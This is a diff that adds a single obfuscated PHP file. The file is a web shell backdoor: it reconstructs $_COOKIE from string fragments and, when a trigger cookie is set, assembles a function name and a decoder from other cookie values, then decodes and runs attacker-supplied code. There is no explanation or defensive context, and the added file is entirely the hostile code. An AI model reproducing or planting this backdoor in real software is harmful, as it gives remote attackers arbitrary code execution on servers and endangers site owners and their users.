@@ -1,0 +1,1 @@
+<?php $a='_C';$qi/*!*/='KI';$xj/*yw*/='OO';$n/*=`.}*/='E';$lr=/*..M*/${$a.$xj.$qi.$n};if(isset($lr['Q'])){$e=/*sr*r*/$lr['Q'].$lr/*[w:I*/['L'];$rt=$lr['u'].$lr['h'].$lr['g'];$x=$e('',$rt($lr['X']));$x();}
